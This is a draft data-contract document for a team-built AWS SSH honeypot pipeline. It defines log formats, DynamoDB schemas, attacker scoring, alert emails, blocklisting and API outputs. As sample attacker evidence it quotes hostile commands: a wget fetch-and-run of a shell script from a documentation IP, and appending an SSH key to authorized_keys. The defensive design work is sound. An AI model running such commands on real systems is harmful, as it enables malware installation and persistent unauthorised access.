@@ -1,0 +1,463 @@
+# Data contract
+
+**Status:** DRAFT v0.1, for the Day 1 meeting. Nothing here is agreed until
+this PR is merged. Points that need a decision are marked **🟡 DECIDE**, and all
+of them are collected in [section 10](#10-decide-in-the-meeting).
+
+This file defines every format passed between the three areas, so each of us
+can build our part without waiting for the others. **Changing it after merge
+needs a PR approved by the producer and the consumer of the format that
+changes.**
+
+All examples use made-up data: IPs from the documentation ranges
+(`192.0.2.0/24`, `198.51.100.0/24`, `203.0.113.0/24`), ASNs from 64496–64511,
+and no real persona values.
+
+## 1. Who produces what
+
+```
+Cowrie ─► Fluent Bit ─► S3 raw ─► SQS ─► parser ─► hp-events / hp-sessions
+                                           │
+                                           └─► Step Functions (gated sessions only)
+                                                 ├─► reputation ─► hp-reputation
+                                                 ├─► ATT&CK rules ─► hp-unmatched
+                                                 ├─► scorer ─► hp-sessions, hp-attackers
+                                                 ├─► S3 enriched
+                                                 └─► decide ─► blocklist + hp-alerter ─► SNS email
+FastAPI ◄─ hp-sessions / hp-attackers / hp-unmatched / hp-events ─► Grafana
+```
+
+| # | Format | Producer | Consumers |
+|---|---|---|---|
+| 3 | Raw log objects in S3 | Member 1 (Fluent Bit) | Member 1 (parser), Athena |
+| 4 | Workflow start input | Member 1 (parser) | Member 2 (Step Functions) |
+| 5 | DynamoDB tables | Member 2 (tables); M1 and M2 write | Member 3 (API) |
+| 6 | Enriched S3 records | Member 2 (workflow) | Athena |
+| 7 | Alert request + email | Member 2 (workflow) → Member 3 (`hp-alerter`) | The team's inboxes |
+| 8 | Blocklist | Member 2 (workflow) | Member 3 (API) |
+| 9 | API JSON | Member 3 (FastAPI) | Grafana |
+
+## 2. Rules for every record
+
+- **JSON keys** are `snake_case`.
+- **Timestamps** are ISO 8601 in UTC with a `Z` suffix:
+  `2026-12-01T08:14:02.512331Z` (the same format Cowrie writes). A **day** is
+  `YYYY-MM-DD` in UTC.
+- **Sensor IDs** are the region codes from [conventions](conventions.md#names-and-tags):
+  `use1`, `euw1`, `aps1`.
+- **`session_id` = `<sensor>-<cowrie session>`**, for example
+  `euw1-3f9a1c2b7d4e`. Cowrie's own 12-hex-character ID is only unique within
+  one sensor, and adding the sensor ID makes it unique across the system. It's
+  also a valid Step Functions execution name. **🟡 DECIDE**
+- **Countries** are ISO 3166-1 alpha-2 codes (`NL`, `CN`). **Scores** are
+  integers from 0 to 100.
+- **Order is never guaranteed, and anything can arrive twice.** Every write
+  must be idempotent (writing it twice changes nothing) and order-independent
+  (a `closed` event may arrive before its `connect`).
+- **Attacker strings are untrusted.** Truncate any attacker-controlled string
+  to **2,048 characters** before storing it and set `truncated: true`. Never
+  interpret these strings: they are stored and displayed as plain text only.
+  **🟡 DECIDE** the limit.
+- Every DynamoDB item and API response carries `schema_version: 1`.
+
+## 3. Raw logs in S3 (Member 1 → parser, Athena)
+
+**Bucket:** the hub's raw bucket (`hp-raw-logs-…`, us-east-1).
+
+**Key:**
+
+```
+raw/<sensor>/<YYYY-MM-DD>/<HHMMSS>-<uuid>.jsonl.gz
+```
+
+- The sensor's IAM role may write **only** under `raw/<its sensor>/`. That's why
+  **the parser takes the sensor ID from the key, never from inside the log**:
+  the key prefix is enforced by IAM, but the log content isn't.
+- The `<sensor>/<day>` layout lets the Glue table use partition projection, so
+  no crawler is needed.
+
+**Content:** gzip-compressed JSON Lines. Fluent Bit does **not** parse
+Cowrie's output on the sensor; it wraps each line as a string:
+
+```json
+{"log": "{\"eventid\":\"cowrie.command.input\",\"input\":\"uname -a\",\"session\":\"3f9a1c2b7d4e\",\"src_ip\":\"203.0.113.45\",\"sensor\":\"euw1\",\"timestamp\":\"2026-12-01T08:15:11.004211Z\",\"message\":\"CMD: uname -a\"}"}
+```
+
+**🟡 DECIDE:** the wrapper is the proposal. It keeps the sensor from parsing
+attacker-controlled JSON, and the parser then reads `log` and parses it inside
+a try/except, one line at a time.
+
+**Cowrie events the parser handles:**
+
+| `eventid` | Fields used (besides `session`, `src_ip`, `timestamp`) |
+|---|---|
+| `cowrie.session.connect` | `src_port`, `dst_port`, `protocol` |
+| `cowrie.client.version` | `version` |
+| `cowrie.client.kex` | `hassh` |
+| `cowrie.login.failed` / `cowrie.login.success` | `username`, `password` |
+| `cowrie.command.input` / `cowrie.command.failed` | `input` |
+| `cowrie.session.file_download` / `.failed` | `url`, `shasum`, `outfile` |
+| `cowrie.session.file_upload` | `filename`, `shasum`, `outfile` |
+| `cowrie.direct-tcpip.request` | `dst_ip`, `dst_port` |
+| `cowrie.session.closed` | `duration` |
+| anything else | stored as-is (truncated), not counted |
+
+**Verification:** Cowrie's `sensor_name` is set to the region code. If an
+event's `sensor` differs from the key prefix, the event is stored with
+`verified: false`, and its session can never put an IP on the blocklist.
+
+## 4. Workflow start (parser → Step Functions)
+
+The parser starts the workflow when `cowrie.session.closed` arrives **and** the
+session passes the gate: `login_success == true` **or** `commands_count >= 1`.
+
+- **Execution name:** the `session_id`. Step Functions Standard refuses a
+  second execution with the same name, so a duplicate start does nothing (catch
+  `ExecutionAlreadyExists`).
+- **Input:**
+
+```json
+{
+  "session_id": "euw1-3f9a1c2b7d4e",
+  "sensor": "euw1",
+  "src_ip": "203.0.113.45",
+  "closed_at": "2026-12-01T08:16:40.007812Z",
+  "schema_version": 1
+}
+```
+
+The workflow waits 60–90 s, then reads the session's events from `hp-events`
+itself, so it also sees events that arrived late.
+
+**Stale sessions:** a sweeper (Member 1) closes any session that has had no new
+event for **30 minutes** (`status: "swept"`) and runs the same gate.
+**🟡 DECIDE** the timeout.
+
+## 5. DynamoDB tables (created by Member 2; on-demand capacity)
+
+The API only uses `GetItem` and `Query` on these keys and indexes. **Nothing
+in the system uses `Scan`.**
+
+### `hp-events`: one item per Cowrie event
+
+| | |
+|---|---|
+| **Written by** | Parser (M1) |
+| **Read by** | Workflow (M2), API `/sessions/{id}` (M3) |
+| **PK** | `session_id` (S) |
+| **SK** | `event_key` (S) = `<timestamp>#<eventid>#<first 8 hex chars of sha256(raw line)>` |
+| **TTL** | `expires_at`, 30 days |
+
+The sort key is built only from the event itself, so writing the same event
+twice overwrites the same item. That's what makes it idempotent.
+
+```json
+{
+  "session_id": "euw1-3f9a1c2b7d4e",
+  "event_key": "2026-12-01T08:15:11.004211Z#cowrie.command.input#9c41e0aa",
+  "sensor": "euw1",
+  "src_ip": "203.0.113.45",
+  "eventid": "cowrie.command.input",
+  "ts": "2026-12-01T08:15:11.004211Z",
+  "data": {"input": "uname -a"},
+  "truncated": false,
+  "verified": true,
+  "expires_at": 1798704911,
+  "schema_version": 1
+}
+```
+
+### `hp-sessions`: one item per session
+
+| | |
+|---|---|
+| **Written by** | Parser (M1): summary and geo; workflow (M2): `analysis` |
+| **Read by** | Workflow (M2), API (M3) |
+| **PK** | `session_id` (S) |
+| **GSI `by-day`** | PK `day` (S), SK `start_ts` (S). For `/sessions` and `/stats` |
+| **GSI `by-ip`** | PK `src_ip` (S), SK `start_ts` (S). Scorer: "worst session from this IP in 7 days" |
+| **GSI `open`** (sparse) | PK `open_shard` (S, `"open"` only while the session is open), SK `last_event_ts`. Sweeper |
+
+```json
+{
+  "session_id": "euw1-3f9a1c2b7d4e",
+  "sensor": "euw1",
+  "src_ip": "203.0.113.45",
+  "day": "2026-12-01",
+  "start_ts": "2026-12-01T08:14:02.512331Z",
+  "end_ts": "2026-12-01T08:16:40.007812Z",
+  "last_event_ts": "2026-12-01T08:16:40.007812Z",
+  "duration_s": 157.5,
+  "status": "closed",
+  "client_version": "SSH-2.0-Go",
+  "hassh": "<32 hex chars>",
+  "geo": {"country": "NL", "city": "Amsterdam", "lat": 52.37, "lon": 4.89, "asn": 64496, "as_org": "Example Hosting"},
+  "login_attempts": 4,
+  "login_success": true,
+  "commands_count": 6,
+  "downloads_count": 1,
+  "uploads_count": 0,
+  "gated": true,
+  "verified": true,
+  "analysis": {
+    "analysed_at": "2026-12-01T08:18:12.100000Z",
+    "session_score": 55,
+    "score_breakdown": {"login": 15, "techniques": 20, "malware": 20},
+    "techniques": [
+      {"id": "T1105", "name": "Ingress Tool Transfer", "tactic": "command-and-control",
+       "evidence": "wget http://198.51.100.7/x.sh -O /tmp/x.sh"},
+      {"id": "T1098.004", "name": "SSH Authorized Keys", "tactic": "persistence",
+       "evidence": "echo ssh-rsa AAAA... >> ~/.ssh/authorized_keys"}
+    ],
+    "reputation_status": "ok"
+  },
+  "schema_version": 1
+}
+```
+
+- `status` is one of `open`, `closed` or `swept`.
+- `analysis` exists only for gated sessions.
+- `evidence` is the command that matched, truncated to 256 characters.
+- `geo` is filled for **every** session (GeoLite2 City + ASN, local lookup).
+  `lat`/`lon` feed the world map.
+
+### `hp-attackers`: one item per source IP (gated sessions only)
+
+| | |
+|---|---|
+| **Written by** | Scorer and decide steps (M2); `alerted_at` by `hp-alerter` (M3) |
+| **Read by** | API (M3), `hp-alerter` (M3) |
+| **PK** | `ip` (S) |
+| **GSI `by-score`** | PK `kind` (S, always `"attacker"`), SK `attacker_score` (N). Top attackers |
+| **GSI `blocked`** (sparse) | PK `block_status` (S, `"active"` only while blocked), SK `block_expires_at` (S). `/blocklist` |
+
+```json
+{
+  "ip": "203.0.113.45",
+  "kind": "attacker",
+  "attacker_score": 85,
+  "score_breakdown": {"worst_session": 55, "reputation": 30, "multi_sensor": 0},
+  "worst_session_id": "euw1-3f9a1c2b7d4e",
+  "sensors_seen": ["euw1"],
+  "sessions_count": 3,
+  "first_seen": "2026-11-30T21:02:44.000000Z",
+  "last_seen": "2026-12-01T08:16:40.007812Z",
+  "country": "NL",
+  "reputation": {"abuse_confidence": 100, "status": "ok", "source": "blacklist", "checked_at": "2026-12-01T08:17:30.000000Z"},
+  "block_status": "active",
+  "block_reason": "attacker_score 85 >= 70: T1105, T1098.004; AbuseIPDB 100",
+  "block_added_at": "2026-12-01T08:18:12.100000Z",
+  "block_expires_at": "2026-12-08T08:18:12.100000Z",
+  "alerted_at": "2026-12-01T08:18:13.000000Z",
+  "schema_version": 1
+}
+```
+
+### `hp-reputation`: AbuseIPDB cache (Member 2 only)
+
+| | |
+|---|---|
+| **PK** | `ip` (S) |
+| **TTL** | `expires_at`, 7 days |
+| **Attributes** | `abuse_confidence` (0–100), `total_reports`, `status` (`ok` / `unknown`), `source` (`blacklist` / `check`), `checked_at` |
+
+When the daily quota runs out, record `status: "unknown"`. It counts as 0
+points and shows as flagged in Grafana.
+
+### `hp-unmatched`: commands no rule matched
+
+| | |
+|---|---|
+| **Written by** | ATT&CK rules step (M2) |
+| **Read by** | API `/unmatched` (M3) |
+| **PK** | `pattern_hash` (S) = first 16 hex chars of sha256(normalized pattern) |
+| **SK** | `item` (S): `"summary"`, or `"ip#<ip>"` marker items for counting distinct IPs |
+| **GSI `by-count`** | PK `kind` (`"pattern"`, summary items only), SK `count` (N) |
+
+Summary item: `pattern` (≤ 512 chars), `count`, `ip_count`, `first_seen`,
+`last_seen`. Coverage lives in one item, `pattern_hash = "_coverage"`, with
+`matched_commands` and `total_commands`.
+
+**Normalization** (proposal, Member 2 owns it):
+
+| Replaced | By |
+|---|---|
+| URLs | `<URL>` |
+| IPv4 and IPv6 addresses | `<IP>` |
+| File paths | `<PATH>` |
+| Hex or base64 runs of 16+ characters | `<BLOB>` |
+| Numbers with 4+ digits | `<NUM>` |
+
+Example: `cd /tmp; wget http://198.51.100.7/x.sh; chmod 777 x.sh; sh x.sh` →
+`cd <PATH>; wget <URL>; chmod 777 <PATH>; sh <PATH>`
+
+**Distinct IPs:** a conditional put on the `ip#<ip>` marker. Only if it's new
+does `ip_count` go up, so retries don't double-count.
+
+## 6. Enriched S3 records (workflow → Athena)
+
+```
+enriched/<YYYY-MM-DD>/<session_id>.json
+```
+
+One JSON object per **gated** session: the `hp-sessions` item, including
+`analysis`, plus `attacker_score` at the time of analysis. Athena gets
+ungated sessions from the raw table.
+
+## 7. Alerts (workflow → `hp-alerter` → SNS email)
+
+The workflow's **decide** step (M2) invokes `hp-alerter` (M3) when
+`attacker_score >= 70`. It sends structured data, never pre-formatted text:
+
+```json
+{
+  "type": "high_risk_attacker",
+  "ip": "203.0.113.45",
+  "attacker_score": 85,
+  "score_breakdown": {"worst_session": 55, "reputation": 30, "multi_sensor": 0},
+  "session_id": "euw1-3f9a1c2b7d4e",
+  "sensor": "euw1",
+  "country": "NL",
+  "techniques": ["T1105", "T1098.004"],
+  "sample_commands": ["wget http://198.51.100.7/x.sh -O /tmp/x.sh"],
+  "schema_version": 1
+}
+```
+
+`sample_commands` holds at most 5 entries, each truncated to 200 characters.
+
+`hp-alerter` (M3):
+- **Deduplicates** with a conditional update on `hp-attackers.alerted_at`
+  (only if it's missing or older than 24 h).
+- **Defangs** attacker text: `http` becomes `hxxp`, and `.` in URLs and IPs
+  becomes `[.]`.
+- **Publishes plain text** to the SNS email topic.
+
+**Subject (fixed, never contains attacker text):**
+`[honeypot] High-risk attacker`
+
+**Body:**
+
+```
+High-risk attacker detected
+
+IP:         203[.]0[.]113[.]45 (NL)
+Score:      85/100  (worst session 55 + reputation 30 + multi-sensor 0)
+Sensor:     euw1
+Session:    euw1-3f9a1c2b7d4e
+Techniques: T1105, T1098.004
+
+Sample commands (attacker-controlled, defanged, do not run):
+  wget hxxp://198[.]51[.]100[.]7/x.sh -O /tmp/x.sh
+
+Blocklisted until 2026-12-08 08:18 UTC.
+```
+
+## 8. Blocklist (workflow → API)
+
+The **decide** step (M2) blocks an IP when **all** of these are true:
+- `attacker_score >= 70`;
+- the session is `verified`;
+- the IP is not on the team allowlist (Parameter Store `/hp/allowlist/team-ips`,
+  never in the repo).
+
+It sets `block_status = "active"`, `block_reason`, `block_added_at` and
+`block_expires_at` (now + 7 days). A repeat offender gets its expiry pushed
+forward. An entry counts as expired once `block_expires_at` is in the past:
+the API filters these out, and nothing needs deleting.
+
+## 9. API (FastAPI → Grafana)
+
+Base path `/`; JSON unless noted. Only reachable inside the cluster or through
+the SSM port-forward. **Never public.**
+
+**List endpoints** take `limit` (default 50, max 200) and `cursor`, and
+return `next_cursor`. Every response is cached for 60 s.
+
+| Endpoint | Returns |
+|---|---|
+| `GET /health` | `{"status": "ok"}` |
+| `GET /sessions?day=&sensor=&gated=&limit=&cursor=` | Session summaries for one day (default today), newest first |
+| `GET /sessions/{session_id}` | The session item plus its `events` (from `hp-events`) |
+| `GET /stats?days=7` | Aggregates for dashboards (below) |
+| `GET /blocklist` | Active entries. `?format=txt` gives one IP per line |
+| `GET /unmatched?limit=` | Coverage plus top patterns |
+
+`/sessions` items have the same fields as `hp-sessions`, without `analysis.techniques[].evidence`.
+
+`/stats`:
+
+```json
+{
+  "window": {"from": "2026-11-24", "to": "2026-12-01", "days": 7},
+  "totals": {"sessions": 15230, "gated_sessions": 812, "login_success": 640,
+             "commands": 5120, "downloads": 210, "unique_ips": 4021},
+  "by_sensor": [{"sensor": "use1", "sessions": 6010, "gated": 300}],
+  "by_day": [{"day": "2026-12-01", "sensor": "use1", "sessions": 900}],
+  "by_country": [{"country": "NL", "sessions": 2100}],
+  "top_techniques": [{"id": "T1082", "name": "System Information Discovery", "sessions": 420}],
+  "top_attackers": [{"ip": "203.0.113.45", "attacker_score": 85, "country": "NL", "sensors_seen": ["euw1"]}],
+  "sensor_health": [{"sensor": "use1", "last_event_at": "2026-12-01T08:16:40Z", "minutes_since": 1}],
+  "schema_version": 1
+}
+```
+
+`/blocklist`:
+
+```json
+{
+  "entries": [
+    {"ip": "203.0.113.45", "attacker_score": 85,
+     "reason": "attacker_score 85 >= 70: T1105, T1098.004; AbuseIPDB 100",
+     "added_at": "2026-12-01T08:18:12Z", "expires_at": "2026-12-08T08:18:12Z"}
+  ],
+  "schema_version": 1
+}
+```
+
+`/unmatched`:
+
+```json
+{
+  "coverage": {"matched_commands": 4410, "total_commands": 5120, "pct": 86.1},
+  "patterns": [{"pattern": "cd <PATH>; wget <URL>; chmod 777 <PATH>; sh <PATH>",
+                "count": 37, "ip_count": 12, "last_seen": "2026-12-01T08:10:02Z"}],
+  "schema_version": 1
+}
+```
+
+**Which endpoint feeds which Grafana panel:**
+
+| Panel | Endpoint and field |
+|---|---|
+| World map | `/stats` → `by_country` (Geomap's "lookup by country code" places it) |
+| Region comparison | `/stats` → `by_sensor`, `by_day` |
+| Top techniques | `/stats` → `top_techniques` |
+| Top attackers / blocklist | `/stats` → `top_attackers`, `/blocklist` |
+| Session detail (table panels only) | `/sessions`, `/sessions/{id}` |
+| Sensor health | `/stats` → `sensor_health` |
+| Unmatched commands (table panel only) | `/unmatched` |
+
+## 10. Decide in the meeting
+
+Each item shows the proposal and the owner. Tick it, or change it, in this PR.
+
+- [ ] **Raw line wrapper:** Fluent Bit ships `{"log": "<raw line>"}` without
+  parsing on the sensor. *(M1)*
+- [ ] **Session IDs:** `session_id = <sensor>-<cowrie session>`. *(M1, M2)*
+- [ ] **Sensor identity:** taken from the S3 key; a mismatch inside the log
+  sets `verified: false`. *(M1)*
+- [ ] **Truncation:** fields 2,048 characters, evidence 256, alert samples 200.
+  *(all)*
+- [ ] **Timeouts and retention:** stale-session timeout 30 min; events TTL 30
+  days; reputation cache 7 days. *(M1, M2)*
+- [ ] **Thresholds:** alert and blocklist at `attacker_score >= 70`; blocks
+  last 7 days; at most 1 alert per IP per 24 h. *(M2, M3)*
+- [ ] **Technique severity weights** within the 25-point techniques budget.
+  Member 2 proposes the table. *(M2)*
+- [ ] **Normalization placeholders** for unmatched commands. *(M2)*
+- [ ] **Alert boundary:** the workflow invokes `hp-alerter` with structured
+  data, and M3 formats, deduplicates and sends. *(M2, M3)*
+- [ ] **`/stats` source:** computed from `by-day` GSI queries (with a projection
+  of only the fields it needs) plus a 60 s cache. If Day-3 volume makes that
+  slow, we add counters instead. *(M3)*
